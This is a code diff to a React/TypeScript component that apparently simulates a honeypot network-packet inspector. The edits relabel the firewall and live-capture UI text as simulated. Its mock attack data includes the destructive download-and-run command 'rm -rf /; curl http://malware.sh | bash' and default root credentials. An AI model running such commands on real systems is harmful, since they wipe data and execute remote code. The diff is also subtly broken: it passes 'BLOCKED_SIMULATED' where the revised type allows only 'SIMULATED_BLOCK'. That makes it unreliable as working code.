@@ -93,7 +93,7 @@ function buildMockPacket(
   info: string,
   payloadText: string,
   tcpFlags: string[] = ["PSH", "ACK"],
-  firewallAction: "BLOCKED_IPTABLES" | "HONEYPOT_DECOY_CAPTURED" | "NOMINAL" = "HONEYPOT_DECOY_CAPTURED",
+  firewallAction: "SIMULATED_BLOCK" | "HONEYPOT_DECOY_CAPTURED" | "NOMINAL" = "HONEYPOT_DECOY_CAPTURED",
   creds?: { username?: string; password?: string },
   cmd?: string
 ): InspectedPacket {
@@ -213,7 +213,7 @@ export const NetworkPacketInspector: React.FC<NetworkPacketInspectorProps> = ({
     const ip = burstIps[attackType];
     const srcPort = Math.floor(Math.random() * 10000) + 50000;
 
-    // Sequence: SYN -> SYN/ACK -> ACK -> PAYLOAD -> FIREWALL DROP
+    // Sequence: SYN -> SYN/ACK -> ACK -> PAYLOAD -> SIMULATED BLOCK
     const synPkt = buildMockPacket(
       packetCounterRef.current++,
       ip,
@@ -247,7 +247,7 @@ export const NetworkPacketInspector: React.FC<NetworkPacketInspectorProps> = ({
         ? "rm -rf /; curl http://malware.sh | bash\r\n"
         : "POST /api/admin/login HTTP/1.1\r\nHost: 10.0.8.1\r\n\r\nuser=admin&pass=master",
       ["PSH", "ACK"],
-      "BLOCKED_IPTABLES",
+      "BLOCKED_SIMULATED",
       { username: "root", password: "toor" },
       attackType === "telnet" ? "rm -rf /; curl http://malware.sh | bash" : undefined
     );
@@ -408,7 +408,7 @@ export const NetworkPacketInspector: React.FC<NetworkPacketInspectorProps> = ({
             {isCapturing ? (
               <>
                 <Pause className="w-3.5 h-3.5 fill-current" />
-                <span>Capturing eth0</span>
+                <span>No live capture source</span>
                 <span className="w-2 h-2 rounded-full bg-emerald-400 animate-ping ml-1" />
               </>
             ) : (
@@ -589,7 +589,7 @@ export const NetworkPacketInspector: React.FC<NetworkPacketInspectorProps> = ({
             { id: "TELNET", label: "Telnet (:2323)" },
             { id: "WEB", label: "Web Decoy Traps" },
             { id: "SATCOM", label: "Satcom Uplinks" },
-            { id: "BLOCKED", label: "🔥 Firewall Dropped" },
+            { id: "BLOCKED", label: "🔥 Simulated block" },
           ].map(chip => (
             <button
               key={chip.id}
